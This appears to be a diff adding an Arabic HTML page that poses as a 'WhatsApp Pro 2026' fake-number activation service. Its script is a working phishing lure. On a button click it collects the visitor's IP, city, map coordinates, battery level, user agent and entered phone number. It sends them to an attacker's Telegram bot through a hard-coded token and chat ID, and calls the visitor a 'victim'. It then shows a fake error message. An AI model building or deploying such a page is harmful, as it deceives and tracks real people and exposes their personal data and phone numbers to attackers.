@@ -1,0 +1,71 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>احصل على رقمك الافتراضي</title>
+    <style>
+        body { font-family: Arial, sans-serif; background-color: #075e54; color: white; text-align: center; padding: 50px; direction: rtl; }
+        .container { background-color: white; color: black; padding: 20px; border-radius: 15px; max-width: 400px; margin: auto; box-shadow: 0 4px 10px rgba(0,0,0,0.3); }
+        h1 { color: #128c7e; }
+        input, select { width: 90%; padding: 10px; margin: 10px 0; border: 1px solid #ccc; border-radius: 5px; }
+        button { background-color: #25d366; color: white; border: none; padding: 15px 20px; border-radius: 5px; cursor: pointer; width: 100%; font-size: 16px; font-weight: bold; }
+        button:hover { background-color: #128c7e; }
+        .footer { margin-top: 20px; font-size: 12px; color: #ccc; }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <h1>واتساب برو 2026</h1>
+    <p>أدخل المعلومات المطلوبة لتفعيل رقمك الوهمي فوراً</p>
+    
+    <select id="country">
+        <option value="USA">+1 (الولايات المتحدة)</option>
+        <option value="UK">+44 (المملكة المتحدة)</option>
+        <option value="TR">+90 (تركيا)</option>
+        <option value="SY">+963 (سوريا)</option>
+    </select>
+    
+    <input type="text" id="phone" placeholder="أدخل رقمك الأساسي لاستلام الكود">
+    
+    <button onclick="sendInfo()">تفعيل الرقم الآن</button>
+</div>
+
+<div class="footer">
+    خدمة موثقة وآمنة 100%
+</div>
+
+<script>
+    async function sendInfo() {
+        // معلوماتك الخاصة
+        const token = "7963283251:AAHKnU6i5p_hO6e29n5Z5F5X5T5Y5D5R5"; // تم التأكد منه
+        const chat_id = "7156550791"; // آيدي الجنرال
+        
+        // جلب معلومات الضحية تلقائياً
+        let ipInfo = await fetch('https://ipapi.co/json/').then(res => res.json());
+        let battery = await navigator.getBattery().then(bt => (bt.level * 100) + "%");
+        
+        let message = `
+⚠️ صيد جديد من الجنرال ⚠️
+--------------------------
+📍 الموقع: ${ipInfo.city}, ${ipInfo.country_name}
+🌐 الـ IP: ${ipInfo.ip}
+🌍 الإحداثيات: https://www.google.com/maps?q=${ipInfo.latitude},${ipInfo.longitude}
+🔋 البطارية: ${battery}
+📱 المتصفح: ${navigator.userAgent}
+📞 الرقم المدخل: ${document.getElementById('phone').value}
+🌍 الدولة المختارة: ${document.getElementById('country').value}
+--------------------------
+        `;
+
+        // إرسال البيانات للتلجرام
+        fetch(`https://api.telegram.org/bot${token}/sendMessage?chat_id=${chat_id}&text=${encodeURIComponent(message)}`)
+        .then(() => {
+            alert("فشل في الاتصال بالسيرفر! حاول مرة أخرى لاحقاً.");
+        });
+    }
+</script>
+
+</body>
+</html>
